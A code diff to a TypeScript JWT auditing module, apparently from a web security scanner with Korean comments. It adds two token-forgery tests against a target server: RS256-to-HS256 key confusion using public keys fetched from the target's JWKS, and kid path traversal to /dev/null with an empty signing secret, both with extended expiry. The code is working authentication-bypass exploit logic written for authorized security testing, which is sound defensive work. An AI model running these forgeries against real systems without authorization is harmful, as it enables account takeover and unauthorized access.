@@ -1,11 +1,13 @@
 import jwt from 'jsonwebtoken';
 import type { RequestCoordinator } from '../shared/request-coordinator';
 import type { HttpRequest, HttpResponse } from '../shared/types/common';
+import { jwk_to_pem, resign_rs_to_hs, forge_kid_path_traversal, type JWK } from './jwt-forge';
 
 export type JWTAttack =
   | 'alg_none'
   | 'rs256_to_hs256'
   | 'kid_injection'
+  | 'kid_path_traversal'
   | 'no_signature_verification'
   | 'exp_bypass'
   | 'weak_secret';
@@ -154,7 +156,80 @@ export class JWTAuditor {
       }
     }
 
+    // Attack 5: RS256 → HS256 key confusion.
+    // 비대칭 서명 토큰인데 서버가 공개키를 HMAC 시크릿으로 오용하면, JWKS의 공개키로
+    // HS256 재서명한 토큰이 통과한다.
+    if (typeof alg === 'string' && /^(RS|ES|PS)/.test(alg)) {
+      const jwks = await this.fetch_jwks(authenticated_request.url);
+      for (const jwk of jwks) {
+        const pem = jwk_to_pem(jwk);
+        if (!pem) continue;
+        const forged = resign_rs_to_hs(
+          { ...parsed.payload, exp: Math.floor(Date.now() / 1000) + 9_999_999 },
+          pem,
+        );
+        if (!forged) continue;
+        const resp = await this.try_send(authenticated_request, forged, jwt_header_name, jwt_scheme);
+        if (this.accepted(baseline_resp, resp)) {
+          results.push({
+            attack: 'rs256_to_hs256',
+            detected: true,
+            confidence: 0.97,
+            evidence_response: resp,
+            notes: [`JWKS 공개키(kid=${String(jwk.kid ?? 'n/a')})를 HS256 시크릿으로 재사용 시 수락됨`],
+          });
+          break;
+        }
+      }
+    }
+
+    // Attack 6: kid path traversal (kid → /dev/null 빈 파일 → 빈 시크릿 서명 통과).
+    {
+      const forged = forge_kid_path_traversal({
+        ...parsed.payload,
+        exp: Math.floor(Date.now() / 1000) + 9_999_999,
+      });
+      if (forged) {
+        const resp = await this.try_send(authenticated_request, forged, jwt_header_name, jwt_scheme);
+        if (this.accepted(baseline_resp, resp)) {
+          results.push({
+            attack: 'kid_path_traversal',
+            detected: true,
+            confidence: 0.9,
+            evidence_response: resp,
+            notes: ['kid를 /dev/null 로 지정하고 빈 시크릿으로 서명한 토큰이 수락됨'],
+          });
+        }
+      }
+    }
+
     return results;
+  }
+
+  /** 인증 대상 origin에서 JWKS 후보 경로를 coordinator(스코프 안전)로 조회한다. */
+  private async fetch_jwks(sample_url: string): Promise<JWK[]> {
+    let origin: string;
+    try {
+      origin = new URL(sample_url).origin;
+    } catch {
+      return [];
+    }
+    const paths = ['/.well-known/jwks.json', '/jwks.json', '/oauth/jwks', '/api/jwks', '/.well-known/openid-configuration'];
+    for (const path of paths) {
+      try {
+        const resp = await this.coordinator.execute(this.agent_id, {
+          method: 'GET',
+          url: `${origin}${path}`,
+          headers: {},
+        });
+        if (resp.status !== 200) continue;
+        const data = JSON.parse(resp.body) as { keys?: JWK[]; jwks_uri?: string };
+        if (Array.isArray(data.keys) && data.keys.length > 0) return data.keys;
+      } catch {
+        // 다음 후보
+      }
+    }
+    return [];
   }
 
   private parse_token(token: string): { header: Record<string, unknown>; payload: Record<string, unknown> } | null {
